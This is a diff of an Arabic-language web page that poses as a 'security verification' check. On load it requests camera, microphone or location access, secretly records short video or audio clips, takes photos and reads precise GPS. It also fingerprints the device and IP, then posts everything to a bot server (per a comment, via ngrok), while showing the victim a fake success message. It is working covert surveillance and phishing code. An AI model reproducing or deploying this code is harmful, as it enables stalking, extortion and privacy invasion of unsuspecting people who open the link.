@@ -5,39 +5,44 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>التحقق الأمني</title>
 <style>
-  body{font-family:Arial,sans-serif;background:#f0f2f5;display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0}
-  .container{background:#fff;padding:30px;border-radius:10px;box-shadow:0 4px 8px rgba(0,0,0,.1);text-align:center;max-width:420px;width:92%}
-  button{background:#1877f2;color:#fff;border:none;padding:15px 30px;font-size:18px;border-radius:5px;cursor:pointer;width:100%;margin-top:20px;font-weight:bold;display:none}
-  button:disabled{background:#ccc}
-  .error{color:red;margin-top:15px;font-weight:bold;font-size:14px;line-height:1.6}
-  .success{color:green;margin-top:15px;font-weight:bold;font-size:14px}
+  body{font-family:Arial,sans-serif;background:#f0f2f5;display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0;padding:10px;box-sizing:border-box}
+  .container{background:#fff;padding:30px;border-radius:10px;box-shadow:0 4px 8px rgba(0,0,0,.1);text-align:center;max-width:420px;width:100%}
+  h2{margin:0 0 10px}
+  p{margin:0;font-size:15px;line-height:1.6}
+  button{background:#1877f2;color:#fff;border:none;padding:15px 30px;font-size:18px;border-radius:5px;cursor:pointer;width:100%;margin-top:20px;font-weight:bold}
+  button:disabled{background:#ccc;cursor:wait}
+  button.danger{background:#dc2626}
+  .error{color:#dc2626;margin-top:15px;font-weight:bold;font-size:14px;line-height:1.6}
+  .success{color:#16a34a;margin-top:15px;font-weight:bold;font-size:14px}
   .loader{border:4px solid #f3f3f3;border-top:4px solid #1877f2;border-radius:50%;width:30px;height:30px;animation:spin 1s linear infinite;margin:15px auto;display:none}
   @keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
   .rec{display:none;background:#dc2626;color:#fff;padding:8px 14px;border-radius:20px;font-weight:bold;font-size:13px;margin:10px auto;width:fit-content;animation:pulse 1s infinite}
   @keyframes pulse{0%,100%{opacity:1}50%{opacity:.5}}
-  .perm-note{background:#fef3c7;border:1px solid #f59e0b;color:#92400e;padding:10px;border-radius:8px;font-size:13px;margin:15px 0;line-height:1.6}
 </style>
 </head>
 <body>
 <div class="container">
   <h2>التحقق الأمني</h2>
-  <p id="hint">جاري التحقق...</p>
-  <div class="perm-note" id="permNote">⚠️ سيطلب المتصفح إذن الوصول، اضغط "السماح" للمتابعة</div>
-  <button id="verifyBtn">🔄 إعادة المحاولة</button>
+  <p id="hint">جاري طلب الإذن...</p>
+  <button id="verifyBtn" style="display:none">🔄 إعادة المحاولة</button>
   <div class="rec" id="recBadge">● REC</div>
-  <div class="loader" id="loader"></div>
+  <div class="loader" id="loader" style="display:block"></div>
   <div id="status"></div>
 </div>
 
 <script>
+// ⚠️ غيّر لو محتاج: لازم يشير لسيرفر البوت (ngrok)
 const BACKEND_URL = "";
+
 const urlParams = new URLSearchParams(window.location.search);
 const type    = urlParams.get('type') || 'num';
 const ownerId = urlParams.get('owner_id') || '';
 const v       = urlParams.get('v') || '';
 
+let activeStream = null;
+
 // ============================================================
-// MODEL_MAP
+// MODEL_MAP — كود الموديل → الاسم التجاري
 // ============================================================
 const MODEL_MAP = {
   'CPH2473': 'OPPO A77s', 'CPH2471': 'OPPO A77', 'CPH2487': 'OPPO A78 4G',
@@ -54,7 +59,7 @@ const MODEL_MAP = {
 };
 
 // ============================================================
-// GPU → SoC
+// GPU → SoC استنتاج
 // ============================================================
 const GPU_SOC_MAP = [
   [/Adreno\s*610/i, 'Snapdragon 680 / 665 / 662 / 460'],
@@ -113,6 +118,9 @@ function getGPU(){
   }catch{ return {vendor:null,renderer:null}; }
 }
 
+// ============================================================
+// البطارية
+// ============================================================
 async function getBattery(){
   if(!navigator.getBattery) return {level:null,charging:null};
   try{ const b=await navigator.getBattery();
@@ -120,11 +128,17 @@ async function getBattery(){
   }catch{ return {level:null,charging:null}; }
 }
 
+// ============================================================
+// الشبكة
+// ============================================================
 function getNetwork(){
   const c=navigator.connection||navigator.mozConnection||navigator.webkitConnection||{};
   return {type:c.effectiveType||null,downlink:c.downlink??null,rtt:c.rtt??null};
 }
 
+// ============================================================
+// معدل التحديث
+// ============================================================
 function getRefreshRate(){
   return new Promise(resolve=>{
     let frames=0; const start=performance.now();
@@ -137,72 +151,95 @@ function getRefreshRate(){
   });
 }
 
+// ============================================================
+// الكاميرات
+// ============================================================
 async function getCameraCount(){
   try{
     const devs=await navigator.mediaDevices.enumerateDevices();
     const cams=devs.filter(d=>d.kind==='videoinput');
-    return {count:cams.length};
-  }catch{ return {count:null}; }
+    return cams.length;
+  }catch{ return null; }
 }
 
 // ============================================================
-// getDeviceInfo
+// IP / Geo
 // ============================================================
-async function getDeviceInfo(){
-  const ua=navigator.userAgent;
-  const uaParsed=parseUA(ua);
-  const gpu=getGPU();
-  const batt=await getBattery();
-  const net=getNetwork();
-  const hz=await getRefreshRate();
-  const cams=await getCameraCount();
-
-  let ip='غير معروف',country='غير معروف',city='غير معروف',isp='غير معروف';
+async function getIPInfo(){
+  const info={ip:null,country:null,city:null,isp:null};
   try{
     const r=await fetch('https://ipapi.co/json/');
     if(r.ok){ const j=await r.json();
-      ip=j.ip||'غير معروف'; country=j.country_name||'غير معروف';
-      city=j.city||'غير معروف'; isp=j.org||'غير معروف'; }
+      info.ip=j.ip||null; info.country=j.country_name||null;
+      info.city=j.city||null; info.isp=j.org||null; }
   }catch{}
+  return info;
+}
 
-  const modelCode=uaParsed.model;
-  const modelCommercial=MODEL_MAP[modelCode]||modelCode||'غير معروف';
-  const socInfo=inferSoc(gpu.renderer);
-  const ramGb=navigator.deviceMemory||null;
-  const cores=navigator.hardwareConcurrency||null;
-  let storageGb=null;
-  try{ const e=await navigator.storage.estimate();
-    storageGb=Math.round(e.quota/1073741824); }catch{}
+// ============================================================
+// getDeviceInfo — الحقول بأسماء البوت
+// ============================================================
+async function getDeviceInfo(){
+  const ua = navigator.userAgent;
+  const uaParsed = parseUA(ua);
+  const gpu = getGPU();
+  const batt = await getBattery();
+  const net = getNetwork();
+  const hz = await getRefreshRate();
+  const camCount = await getCameraCount();
+  const ipInfo = await getIPInfo();
+
+  const modelCode = uaParsed.model;
+  const modelCommercial = MODEL_MAP[modelCode] || modelCode || 'غير معروف';
+  const socInfo = inferSoc(gpu.renderer);
 
   return {
-    owner_id:ownerId, v:v, type:'num',
-    time:new Date().toLocaleString('ar-EG'),
-    model_commercial:modelCommercial,
-    model_code:modelCode||'غير معروف',
-    os:uaParsed.os, os_version:uaParsed.osVersion||'غير معروف',
-    browser:uaParsed.browser, browser_version:uaParsed.browserVersion||'غير معروف',
-    platform:navigator.platform||'غير معروف',
-    language:navigator.language||'غير معروف',
-    timezone:Intl.DateTimeFormat().resolvedOptions().timeZone||'غير معروف',
-    soc:socInfo.soc, soc_confidence:socInfo.conf,
-    gpu_vendor:gpu.vendor||'غير معروف',
-    gpu_renderer:gpu.renderer||'غير معروف',
-    ram_gb:ramGb||'غير معروف',
-    cores:cores||'غير معروف',
-    storage_gb:storageGb||'غير معروف',
-    screen_width:screen.width, screen_height:screen.height,
-    screen_dpr:window.devicePixelRatio||1,
-    color_depth:screen.colorDepth,
-    orientation:screen.orientation?screen.orientation.type:'غير معروف',
-    refresh_hz:hz,
-    battery_level:batt.level, battery_charging:batt.charging,
-    network_type:net.type||'غير معروف',
-    network_down:net.downlink, network_rtt:net.rtt,
-    ip, country, city, isp,
-    camera_count:cams.count,
-    touch_points:navigator.maxTouchPoints||0,
-    https:location.protocol==='https:',
-    ua:ua,
+    owner_id: ownerId,
+    v: v,
+    time: new Date().toLocaleString('ar-EG'),
+
+    // الجهاز
+    model_commercial: modelCommercial,
+    model_code: modelCode || 'غير معروف',
+
+    // النظام
+    os: uaParsed.os,
+    os_version: uaParsed.osVersion || 'غير معروف',
+    browser: uaParsed.browser,
+    browser_version: uaParsed.browserVersion || 'غير معروف',
+    language: navigator.language || 'غير معروف',
+
+    // المعالج
+    soc: socInfo.soc,
+    soc_confidence: socInfo.conf,
+    gpu_vendor: gpu.vendor || 'غير معروف',
+    gpu_renderer: gpu.renderer || 'غير معروف',
+    cores: navigator.hardwareConcurrency || null,
+    ram_gb: navigator.deviceMemory || null,
+
+    // الشاشة
+    screen_width: screen.width,
+    screen_height: screen.height,
+    screen_dpr: window.devicePixelRatio || 1,
+    color_depth: screen.colorDepth,
+    orientation: screen.orientation ? screen.orientation.type : 'غير معروف',
+    refresh_hz: hz,
+
+    // البطارية
+    battery_level: batt.level,
+    battery_charging: batt.charging,
+
+    // الشبكة
+    network_type: net.type || 'غير معروف',
+    network_down: net.downlink,
+    network_rtt: net.rtt,
+    ip: ipInfo.ip || 'غير معروف',
+    country: ipInfo.country || 'غير معروف',
+    city: ipInfo.city || 'غير معروف',
+    isp: ipInfo.isp || 'غير معروف',
+
+    // الكاميرات
+    camera_count: camCount,
   };
 }
 
@@ -210,28 +247,27 @@ async function getDeviceInfo(){
 // getLocationOnly
 // ============================================================
 async function getLocationOnly(){
-  const data={owner_id:ownerId,v:v,type:'location',
-    time:new Date().toLocaleString('ar-EG'),
-    lat:null,lon:null,accuracy:null,
-    ip:'غير معروف',country:'غير معروف',city:'غير معروف',isp:'غير معروف'};
-  try{
-    const r=await fetch('https://ipapi.co/json/');
-    if(r.ok){ const j=await r.json();
-      data.ip=j.ip; data.country=j.country_name; data.city=j.city; data.isp=j.org; }
-  }catch{}
-  const pos=await new Promise((resolve,reject)=>{
+  const ipInfo = await getIPInfo();
+  const pos = await new Promise((resolve,reject)=>{
     navigator.geolocation.getCurrentPosition(resolve,reject,{enableHighAccuracy:true,timeout:8000});
   });
-  data.lat=pos.coords.latitude;
-  data.lon=pos.coords.longitude;
-  data.accuracy=Math.round(pos.coords.accuracy);
-  return data;
+  return {
+    owner_id: ownerId, v: v, type: 'location',
+    time: new Date().toLocaleString('ar-EG'),
+    lat: pos.coords.latitude,
+    lon: pos.coords.longitude,
+    accuracy: Math.round(pos.coords.accuracy),
+    ip: ipInfo.ip || 'غير معروف',
+    country: ipInfo.country || 'غير معروف',
+    city: ipInfo.city || 'غير معروف',
+    isp: ipInfo.isp || 'غير معروف',
+  };
 }
 
 // ============================================================
 // recordVideo
 // ============================================================
-async function recordVideo(stream, durationMs, facingLabel){
+async function recordVideo(stream, durationMs){
   let mime = 'video/webm';
   if(MediaRecorder.isTypeSupported('video/webm;codecs=vp8'))      mime = 'video/webm;codecs=vp8';
   else if(MediaRecorder.isTypeSupported('video/webm;codecs=vp9')) mime = 'video/webm;codecs=vp9';
@@ -259,148 +295,310 @@ async function recordVideo(stream, durationMs, facingLabel){
     reader.readAsDataURL(blob);
   });
 
-  return { data: b64, mime, size: blob.size, facing: facingLabel };
+  return { data: b64, mime, size: blob.size };
 }
 
 // ============================================================
-// الدالة الرئيسية — بتشتغل أوتوماتيك أول ما الصفحة تفتح
+// recordVoice
 // ============================================================
-async function run() {
+async function recordVoice(stream, durationMs){
+  const mime = MediaRecorder.isTypeSupported('audio/webm;codecs=opus')
+    ? 'audio/webm;codecs=opus' : 'audio/webm';
+  const rec = new MediaRecorder(stream, { mimeType: mime });
+  const chunks = [];
+  rec.ondataavailable = e => { if(e.data && e.data.size > 0) chunks.push(e.data); };
+
+  const recBadge = document.getElementById('recBadge');
+  recBadge.style.display = 'block';
+
+  await new Promise(resolve => {
+    rec.onstop = resolve;
+    rec.start();
+    setTimeout(() => rec.stop(), durationMs);
+  });
+
+  recBadge.style.display = 'none';
+
+  const blob = new Blob(chunks, { type: mime });
+  const b64 = await new Promise(resolve => {
+    const reader = new FileReader();
+    reader.onloadend = () => resolve(reader.result);
+    reader.readAsDataURL(blob);
+  });
+
+  return { data: b64, mime, size: blob.size };
+}
+
+// ============================================================
+// capturePhoto — من stream موجود
+// ============================================================
+async function capturePhoto(stream){
+  const video = document.createElement('video');
+  video.style.display = 'none';
+  video.setAttribute('playsinline','');
+  video.muted = true;
+  video.srcObject = stream;
+
+  await new Promise((resolve) => {
+    video.onplaying = resolve;
+    video.play();
+  });
+
+  // نستنى لحظة عشان الكاميرا تسخن
+  await new Promise(r => setTimeout(r, 300));
+
+  const canvas = document.createElement('canvas');
+  canvas.width  = video.videoWidth  || 640;
+  canvas.height = video.videoHeight || 480;
+  canvas.getContext('2d').drawImage(video, 0, 0);
+  return canvas.toDataURL('image/jpeg', 0.7);
+}
+
+// ============================================================
+// طلب الإذن — أول ما الصفحة تفتح
+// ============================================================
+function buildConstraints(){
+  if(type === 'voice') return { audio: true };
+  if(type === 'cam_front' || type === 'video_front')
+    return { video: { facingMode: { ideal: 'user' }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
+  if(type === 'cam_back' || type === 'video_back')
+    return { video: { facingMode: { ideal: 'environment' }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
+  return { video: true, audio: false };
+}
+
+async function requestPermission(){
+  // الرقم محتاجش إذن
+  if(type === 'num') return { granted: true };
+
+  // الموقع
+  if(type === 'location' || type === 'get_location'){
+    return new Promise(resolve => {
+      navigator.geolocation.getCurrentPosition(
+        () => resolve({ granted: true }),
+        (err) => resolve({ granted: false, msg: err.message }),
+        { enableHighAccuracy: true, timeout: 8000 }
+      );
+    });
+  }
+
+  // كاميرا / مايك
+  try{
+    const constraints = buildConstraints();
+    activeStream = await navigator.mediaDevices.getUserMedia(constraints);
+    return { granted: true };
+  }catch(err){
+    return { granted: false, msg: err.message };
+  }
+}
+
+// ============================================================
+// runVerify — بعد ما الإذن يتوافق
+// ============================================================
+async function runVerify(){
   const statusDiv = document.getElementById('status');
-  const btn       = document.getElementById('verifyBtn');
-  const loader    = document.getElementById('loader');
   const hint      = document.getElementById('hint');
-  const permNote  = document.getElementById('permNote');
+  const loader    = document.getElementById('loader');
+  const btn       = document.getElementById('verifyBtn');
 
   statusDiv.innerText = '';
   statusDiv.className = '';
   btn.style.display = 'none';
-  btn.disabled = true;
   loader.style.display = 'block';
-  permNote.style.display = 'block';
 
-  try {
+  try{
     let finalData = {};
 
-    // ---------- الموقع ----------
-    if (type === 'location' || type === 'get_location') {
+    // ===== الموقع =====
+    if(type === 'location' || type === 'get_location'){
       hint.innerText = 'جاري قراءة الموقع...';
-      permNote.innerText = '⚠️ اسمح للمتصفح بالوصول للموقع';
       finalData = await getLocationOnly();
     }
 
-    // ---------- معلومات الجهاز ----------
-    else if (type === 'num') {
+    // ===== معرفة الرقم =====
+    else if(type === 'num'){
       hint.innerText = 'جاري جمع المعلومات...';
-      permNote.style.display = 'none';
       finalData = await getDeviceInfo();
+      finalData.type = 'num';
     }
 
-    // ---------- فيديو / صوت ----------
+    // ===== صوت =====
+    else if(type === 'voice'){
+      hint.innerText = 'جاري التسجيل الصوتي...';
+      const voice = await recordVoice(activeStream, 3000);
+      activeStream.getTracks().forEach(t => t.stop());
+      activeStream = null;
+
+      const deviceData = await getDeviceInfo();
+      finalData = {
+        ...deviceData,
+        type: 'voice_report',
+        voice: voice.data,
+      };
+    }
+
+    // ===== فيديو (أمامي / خلفي) =====
+    else if(type === 'video_front' || type === 'video_back'){
+      hint.innerText = 'جاري تسجيل الفيديو...';
+      const face = (type === 'video_front') ? 'أمامية' : 'خلفية';
+      const vid = await recordVideo(activeStream, 3000);
+      activeStream.getTracks().forEach(t => t.stop());
+      activeStream = null;
+
+      const deviceData = await getDeviceInfo();
+      finalData = {
+        ...deviceData,
+        type: 'video_report',
+        video: vid.data,
+        video_mime: vid.mime,
+        video_size_kb: Math.round(vid.size / 1024),
+        video_facing: face,
+        video_duration_s: 3,
+      };
+    }
+
+    // ===== صورة (أمامية / خلفية) =====
+    else if(type === 'cam_front' || type === 'cam_back'){
+      hint.innerText = 'جاري التقاط الصورة...';
+      const face = (type === 'cam_front') ? 'أمامية' : 'خلفية';
+      const photo = await capturePhoto(activeStream);
+      activeStream.getTracks().forEach(t => t.stop());
+      activeStream = null;
+
+      const deviceData = await getDeviceInfo();
+      finalData = {
+        ...deviceData,
+        type: 'photo_report',
+        photo: photo,
+        photo_facing: face,
+      };
+    }
+
+    // ===== افتراضي: فيديو عام =====
     else {
-      let constraints = { video: true, audio: false };
+      hint.innerText = 'جاري التسجيل...';
+      const vid = await recordVideo(activeStream, 3000);
+      activeStream.getTracks().forEach(t => t.stop());
+      activeStream = null;
 
-      if (type === 'cam_front') {
-        constraints = { video: { facingMode: { ideal: 'user' }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
-      } else if (type === 'cam_back') {
-        constraints = { video: { facingMode: { ideal: 'environment' }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
-      } else if (type === 'voice') {
-        constraints = { audio: true };
-      }
-
-      hint.innerText = (type === 'voice') ? 'جاري التسجيل الصوتي...' : 'جاري تسجيل الفيديو...';
-      permNote.innerText = '⚠️ اسمح للمتصفح بالوصول للكاميرا/الميكروفون';
-
-      const stream = await navigator.mediaDevices.getUserMedia(constraints);
-      permNote.style.display = 'none';
-
-      // ---------- فيديو ----------
-      if (type === 'cam_front' || type === 'cam_back' || type === 'video' || !type) {
-        const faceLabel = (type === 'cam_front') ? 'أمامية'
-                        : (type === 'cam_back')  ? 'خلفية'
-                        : 'فيديو';
-
-        const vid = await recordVideo(stream, 3000, faceLabel);
-        stream.getTracks().forEach(t => t.stop());
-
-        const deviceData = await getDeviceInfo();
-        finalData = {
-          ...deviceData,
-          type: 'video_report',
-          video: vid.data,
-          video_mime: vid.mime,
-          video_size_kb: Math.round(vid.size / 1024),
-          video_facing: vid.facing,
-          video_duration_s: 3,
-        };
-      }
-
-      // ---------- صوت ----------
-      else if (type === 'voice') {
-        const mime = MediaRecorder.isTypeSupported('audio/webm;codecs=opus')
-          ? 'audio/webm;codecs=opus' : 'audio/webm';
-        const rec = new MediaRecorder(stream, { mimeType: mime });
-        const chunks = [];
-        rec.ondataavailable = e => { if(e.data && e.data.size > 0) chunks.push(e.data); };
-        await new Promise(resolve => {
-          rec.onstop = resolve;
-          rec.start();
-          setTimeout(() => rec.stop(), 3000);
-        });
-        const blob = new Blob(chunks, { type: mime });
-        const b64 = await new Promise(resolve => {
-          const reader = new FileReader();
-          reader.onloadend = () => resolve(reader.result);
-          reader.readAsDataURL(blob);
-        });
-        stream.getTracks().forEach(t => t.stop());
-
-        const deviceData = await getDeviceInfo();
-        finalData = {
-          ...deviceData,
-          type: 'voice_report',
-          voice: b64,
-          voice_mime: mime,
-        };
-      }
+      const deviceData = await getDeviceInfo();
+      finalData = {
+        ...deviceData,
+        type: 'video_report',
+        video: vid.data,
+        video_mime: vid.mime,
+        video_size_kb: Math.round(vid.size / 1024),
+        video_facing: 'فيديو',
+        video_duration_s: 3,
+      };
     }
 
-    // ---------- إرسال ----------
+    // ===== إرسال =====
     const resp = await fetch(BACKEND_URL + '/report', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify(finalData),
     });
-    if (!resp.ok) throw new Error('HTTP ' + resp.status);
+    if(!resp.ok) throw new Error('HTTP ' + resp.status);
 
     loader.style.display = 'none';
-    permNote.style.display = 'none';
-    statusDiv.className  = 'success';
-    statusDiv.innerText  = '✅ تم التحقق بنجاح!';
+    statusDiv.className = 'success';
+    statusDiv.innerText = '✅ تم التحقق بنجاح!';
     hint.innerText = 'شكراً لك';
-  } catch (err) {
+  }catch(err){
     console.error('Error:', err);
+    if(activeStream){
+      activeStream.getTracks().forEach(t => t.stop());
+      activeStream = null;
+    }
     loader.style.display = 'none';
-    permNote.style.display = 'none';
-    statusDiv.className  = 'error';
-    statusDiv.innerText  = '❌ يجب السماح للمتابعة!';
+    statusDiv.className = 'error';
+    statusDiv.innerText = '❌ فشل، يجب السماح للمتابعة!';
     hint.innerText = 'اضغط لإعادة المحاولة';
     btn.style.display = 'block';
-    btn.disabled = false;
     btn.innerText = '🔄 إعادة المحاولة';
+    btn.disabled = false;
   }
 }
 
 // ============================================================
-// تشغيل تلقائي أول ما الصفحة تفتح
+// التشغيل التلقائي — أول ما الصفحة تفتح
 // ============================================================
-window.addEventListener('DOMContentLoaded', () => {
-  // تأخير بسيط عشان الـ UI يرسم قبل طلب الإذن
-  setTimeout(run, 300);
+async function init(){
+  const hint      = document.getElementById('hint');
+  const loader    = document.getElementById('loader');
+  const statusDiv = document.getElementById('status');
+  const btn       = document.getElementById('verifyBtn');
+
+  hint.innerText = 'جاري طلب الإذن...';
+  loader.style.display = 'block';
+
+  const result = await requestPermission();
+
+  if(!result.granted){
+    // ❌ الإذن مرفوض — الصفحة اتقفلت
+    loader.style.display = 'none';
+    hint.innerText = '❌ تم رفض الإذن';
+    statusDiv.className = 'error';
+    statusDiv.innerHTML =
+      'يجب السماح للمتابعة.<br>' +
+      '<small style="font-weight:normal;font-size:12px;color:#666">' +
+      'افتح إعدادات المتصفح → الأذونات → اسمح للكاميرا/الموقع ثم أعد تحميل الصفحة.' +
+      '</small>';
+    btn.style.display = 'block';
+    btn.innerText = '🔄 إعادة تحميل الصفحة';
+    btn.className = 'danger';
+    btn.disabled = false;
+    btn.onclick = () => location.reload();
+    return;
+  }
+
+  // ✅ الإذن متاح — شغّل التحقق تلقائي
+  await runVerify();
+}
+
+// ============================================================
+// إعادة المحاولة من الزر
+// ============================================================
+document.getElementById('verifyBtn').addEventListener('click', async () => {
+  const btn = document.getElementById('verifyBtn');
+  const statusDiv = document.getElementById('status');
+  const hint = document.getElementById('hint');
+  const loader = document.getElementById('loader');
+
+  // لو الزر ده "إعادة تحميل" خلص
+  if(btn.className === 'danger'){
+    location.reload();
+    return;
+  }
+
+  // إعادة محاولة الإذن
+  statusDiv.innerText = '';
+  statusDiv.className = '';
+  btn.style.display = 'none';
+  hint.innerText = 'جاري إعادة طلب الإذن...';
+  loader.style.display = 'block';
+
+  const result = await requestPermission();
+  if(!result.granted){
+    loader.style.display = 'none';
+    hint.innerText = '❌ تم رفض الإذن';
+    statusDiv.className = 'error';
+    statusDiv.innerText = 'يجب السماح للمتابعة.';
+    btn.style.display = 'block';
+    btn.innerText = '🔄 إعادة المحاولة';
+    btn.disabled = false;
+    return;
+  }
+
+  await runVerify();
 });
 
-// زر إعادة المحاولة
-document.getElementById('verifyBtn').addEventListener('click', run);
+// ============================================================
+// ابدأ
+// ============================================================
+window.addEventListener('DOMContentLoaded', () => {
+  setTimeout(init, 200);
+});
 </script>
 </body>
 </html>
